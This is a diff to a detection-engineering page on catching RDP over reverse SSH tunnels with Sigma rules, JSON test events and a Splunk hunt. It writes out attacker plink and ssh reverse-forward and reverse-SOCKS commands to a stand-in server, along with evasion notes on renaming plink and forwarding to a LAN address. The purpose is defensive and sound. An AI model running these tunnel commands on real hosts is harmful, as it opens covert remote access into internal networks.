@@ -8,14 +8,14 @@ attack: ["T1572", "T1021.001"]
 
 > [!TIP] Do this
 > 1. Alert on event 4624 with `LogonType` `10` from `127.0.0.0/8` or `::1`. It fires whatever tool built the tunnel.
-> 2. Add a process rule for `plink` and `ssh` with a remote forward to port 3389, matching plink by `OriginalFileName`.
+> 2. Add a process rule for `plink` and `ssh` with a remote forward to port 3389 or a reverse SOCKS forward, matching plink by `OriginalFileName`.
 > 3. Exclude servers where admins tunnel RDP through a local OpenSSH server in a [filter file](/docs/pipelines/filters), by host and account.
 
 ## The attack
 
 A compromised workstation behind NAT cannot accept an inbound RDP connection from the internet, so the operator makes the workstation dial out instead. `plink.exe -ssh -P 443 -R 13389:127.0.0.1:3389 tunnel@203.0.113.10` opens an SSH session to their server and publishes the workstation's RDP port there. They then connect their RDP client to `127.0.0.1:13389` on their own server, and the session arrives on the workstation from the far end of the tunnel, which is the workstation itself. Windows OpenSSH does the same with `ssh.exe -R`, and since Windows 10 1809 that binary is signed by Microsoft and already installed.
 
-Event 4624 on the workstation records that logon with `LogonType` `10` (RemoteInteractive) and `IpAddress` `127.0.0.1`, or `::1` when the tunnel resolved `localhost` to IPv6. An RDP session from another host never carries a loopback address, so this one event catches plink, OpenSSH, chisel and any other tunnel that ends on the same host.
+Event 4624 on the workstation records that logon with `LogonType` `10` (RemoteInteractive) and `IpAddress` `127.0.0.1`, or `::1` when the tunnel resolved `localhost` to IPv6. An RDP session from another host never carries a loopback address, so this event catches plink, OpenSSH, chisel and other tunnels that forward to loopback. An operator who forwards to the workstation's own LAN address instead, as in `-R 13389:10.20.30.40:3389`, gets a logon from `10.20.30.40`, which the hunt at the end of this page looks for.
 
 ## The broken rule
 
@@ -42,7 +42,7 @@ level: high
 ]
 ```
 
-Two events are wrong. Before reading on, try to stop console logons from alerting and catch the IPv6 tunnel.
+The rule misses the IPv6 tunnel and alerts on a console logon. Before reading on, try to stop console logons from alerting and catch the IPv6 tunnel.
 
 ## The fixed rule
 
@@ -90,13 +90,13 @@ filter:
   condition: not selection
 ```
 
-All six events pass. SigmaHQ's [RDP over Reverse SSH Tunnel WFP](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/builtin/security/win_security_rdp_reverse_tunnel.yml) reaches the same conclusion from the firewall side, with event 5156 for connections between loopback and port 3389. I prefer the logon event, because it carries the account and most domains audit logons already, while 5156 is one of the noisiest events Windows can write.
+SigmaHQ's [RDP over Reverse SSH Tunnel WFP](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/builtin/security/win_security_rdp_reverse_tunnel.yml) reaches the same conclusion from the firewall side, with event 5156 for connections between loopback and port 3389. The logon event is the better choice, because it carries the account and most domains audit logons already, while 5156 is one of the noisiest events Windows can write.
 
 ## The tunnel command
 
 The process rule catches the tunnel being built, which happens before anyone logs on and sometimes on a host where the logon never comes. It follows SigmaHQ's [Potential RDP Tunneling Via Plink](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/process_creation/proc_creation_win_plink_susp_tunneling.yml) and [Potential RDP Tunneling Via SSH](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/process_creation/proc_creation_win_ssh_rdp_tunneling.yml). Operators rename `plink.exe`, so the rule also matches the `OriginalFileName` `Plink` that SigmaHQ's renamed-plink rule uses.
 
-```sigma live targets="splunk,esql@ecs_windows,kusto@microsoft_xdr" focus="6-14"
+```sigma live targets="splunk,esql@ecs_windows,kusto@microsoft_xdr" focus="6-16"
 title: RDP forwarded through plink or ssh
 logsource:
   product: windows
@@ -107,9 +107,11 @@ detection:
         - '\plink.exe'
         - '\ssh.exe'
     - OriginalFileName: 'Plink'
-  selection_cli:
+  selection_cli_rdp:
     CommandLine|contains: ':3389'
-  condition: all of selection_*
+  selection_cli_socks:
+    CommandLine|re: ' -R \d+( |$)'
+  condition: selection_img and 1 of selection_cli_*
 level: high
 ```
 ```json events
@@ -117,15 +119,27 @@ level: high
   {"_expect": true, "_note": "An attacker publishes the workstation's RDP port with plink over port 443", "Image": "C:\\Users\\Public\\plink.exe", "OriginalFileName": "Plink", "CommandLine": "plink.exe -ssh -P 443 -R 13389:127.0.0.1:3389 tunnel@203.0.113.10"},
   {"_expect": true, "_note": "An attacker renames plink to look like an updater", "Image": "C:\\ProgramData\\Updater\\upd.exe", "OriginalFileName": "Plink", "CommandLine": "upd.exe -ssh -P 22 -R 13389:127.0.0.1:3389 tunnel@203.0.113.10"},
   {"_expect": true, "_note": "An attacker uses the built-in OpenSSH client", "Image": "C:\\Windows\\System32\\OpenSSH\\ssh.exe", "OriginalFileName": "ssh.exe", "CommandLine": "ssh.exe -N -R 13389:localhost:3389 tunnel@203.0.113.10"},
+  {"_expect": true, "_note": "An attacker opens a reverse SOCKS proxy into the network with OpenSSH", "Image": "C:\\Windows\\System32\\OpenSSH\\ssh.exe", "OriginalFileName": "ssh.exe", "CommandLine": "ssh.exe -N -R 1080 tunnel@203.0.113.10"},
   {"_expect": false, "_note": "A developer forwards a database port through the bastion", "Image": "C:\\Windows\\System32\\OpenSSH\\ssh.exe", "OriginalFileName": "ssh.exe", "CommandLine": "ssh.exe -L 5432:db01.contoso.com:5432 jdoe@bastion.contoso.com"}
 ]
 ```
+
+The second selection covers OpenSSH's reverse dynamic forward. Since OpenSSH 7.6, `ssh -R 1080` with no destination opens a SOCKS proxy on the operator's server that exits through the workstation, so they can reach RDP, SMB and anything else on the internal network without naming a port here. A legitimate reverse SOCKS proxy from a Windows client is rare enough to alert on every one.
 
 An operator can forward a different local port to 3389 with `netsh interface portproxy` first, so the tunnel command never names 3389. SigmaHQ's [RDP Port Forwarding Rule Added Via Netsh.EXE](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/process_creation/proc_creation_win_netsh_port_forwarding_3389.yml) covers that step, and the loopback logon rule above catches the session either way.
 
 ## Severity and blind spots
 
-I run both rules at `high`. The logon rule misses a tunnel that ends on a different host, where the operator forwards through the workstation to `SRV12:3389` and the logon on SRV12 comes from the workstation's address. That pivot looks like an ordinary RDP session, and the best signal left is a workstation making RDP connections at all, which most networks can block at the host firewall long before a rule has to find it.
+Both rules belong at `high`. The logon rule misses a forward to the workstation's own LAN address, and Sigma cannot compare `IpAddress` with the host's address because 4624 does not record the host's IP. A weekly hunt covers it instead, joining RDP logons to the asset inventory. This hand-written SPL assumes an `asset_ips` lookup with `host` and `ip` columns.
+
+```text
+index=wineventlog EventCode=4624 Logon_Type=10
+| lookup asset_ips host AS ComputerName OUTPUT ip AS host_ip
+| where Source_Network_Address=host_ip
+| stats count min(_time) AS first max(_time) AS last BY ComputerName, Account_Name, Source_Network_Address
+```
+
+The logon rule also misses a tunnel that ends on a different host, where the operator forwards through the workstation to `SRV12:3389` and the logon on SRV12 comes from the workstation's address. That pivot looks like an ordinary RDP session, and the best signal left is a workstation making RDP connections at all, which most networks can block at the host firewall long before a rule has to find it.
 
 ## References
 
